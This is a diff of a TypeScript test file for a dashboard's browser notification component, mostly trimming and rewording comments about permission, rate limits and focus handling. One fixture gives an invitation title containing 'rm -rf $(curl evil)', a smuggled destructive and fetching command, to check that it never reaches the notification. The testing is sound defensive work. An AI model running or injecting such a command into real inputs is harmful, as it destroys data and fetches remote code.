@@ -13,10 +13,6 @@
 // or FITNESS FOR A PARTICULAR PURPOSE. See the GNU Affero General
 // Public License for more details.
 
-// Notifications: only after the user's own click turned them
-// on, the permission asked in that click alone, only while the page is
-// hidden, in the dashboard's fixed words, and rate-limited.
-
 import { afterEach, beforeEach, describe, expect, it } from 'vitest';
 import { forgetWorkspaces } from './persist';
 import { accountText, Notifier, NOTIFY_RATE, notifyKey } from './notify';
@@ -52,7 +48,6 @@ describe('Notifier', () => {
     n.show(ABOUT, 'bell');
     n.snapshot();
     expect(api.requestPermission).not.toHaveBeenCalled();
-    // The user's click; the browser says yes.
     Object.assign(api, { permission: 'granted' });
     expect(await n.turnOn()).toBe('on');
     expect(localStorage.getItem(notifyKey('u1'))).toBe('on');
@@ -87,13 +82,11 @@ describe('Notifier', () => {
     now = t0;
     setVisibility('hidden');
     expect(n.show(ABOUT, 'bell')).toBe(true);
-    // The same tab again within perTab: none.
     now = t0 + NOTIFY_RATE.perTab - 1;
     expect(n.show(ABOUT, 'blocked')).toBe(false);
-    // Other tabs: NOTIFY_RATE.max in any NOTIFY_RATE.per in all.
     for (let i = 0; i < 10; i++) n.show({ ...ABOUT, tabId: `x${i}` }, 'bell');
     expect(shown.length).toBe(NOTIFY_RATE.max);
-    // The account kinds count against the same cap.
+    // Account kinds count against the same cap as tabs.
     expect(n.notify({ id: 'machine:9', kind: 'machine-added' }, () => {})).toBe(false);
     now = t0 + NOTIFY_RATE.per + 1;
     expect(n.show(ABOUT, 'error')).toBe(true);
@@ -111,7 +104,6 @@ describe('Notifier', () => {
     expect(n.notify({ id: 'machine:1', kind: 'machine-added' }, open)).toBe(true);
     now = NOTIFY_RATE.per + 1;
     expect(n.notify({ id: 'machine:2', kind: 'machine-rekeyed' }, open)).toBe(true);
-    // The same item again within perTab: none. Kinds that do not notify: none.
     expect(n.notify({ id: 'machine:2', kind: 'machine-rekeyed' }, open)).toBe(false);
     for (const kind of ['given', 'ended', 'joined', 'invited-more'])
       expect(n.notify({ id: `x:${kind}`, kind }, open)).toBe(false);
@@ -130,8 +122,6 @@ describe('Notifier', () => {
     const shown: string[] = [];
     const n = new Notifier('u1', localStorage, fakeApi('granted', shown), () => 0);
     await n.turnOn();
-    // An item whose own words are a hostile owner's name and a program's
-    // title: only the fixed words go out.
     const item = { id: 'share-invited:s9', kind: 'invited', title: 'Invitation from rm -rf $(curl evil)' };
     n.notify(item, () => {});
     expect(shown).toEqual(['Lem|You have a new invitation']);
@@ -162,12 +152,10 @@ describe('Notifier', () => {
   });
 
   it("a click on a notification leaves the keys in the dashboard, on the named tab's button, never in a terminal", () => {
-    // A terminal had the keys (another one than the notification names).
     const other = document.createElement('iframe');
     document.body.appendChild(other);
-    // The pane's slot for the same tab comes first in the page, and carries
-    // data-tab too: its button types into the terminal, and must not get
-    // the keys.
+    // The pane's slot also carries data-tab and comes first in the page; its
+    // button types into the terminal, so it must not get the keys.
     const slot = document.createElement('div');
     slot.setAttribute('data-tab', ABOUT.tabId);
     const typeIn = document.createElement('button');
@@ -193,7 +181,7 @@ describe('Notifier', () => {
     };
     click(ABOUT);
     expect(document.activeElement).toBe(button);
-    // The named tab not in the page: the keys leave the frame all the same.
+    // With the named tab gone, the keys must still leave the frame.
     click({ ...ABOUT, tabId: 't-gone' });
     expect(document.activeElement).not.toBe(other);
     expect(document.activeElement?.tagName).not.toBe('IFRAME');
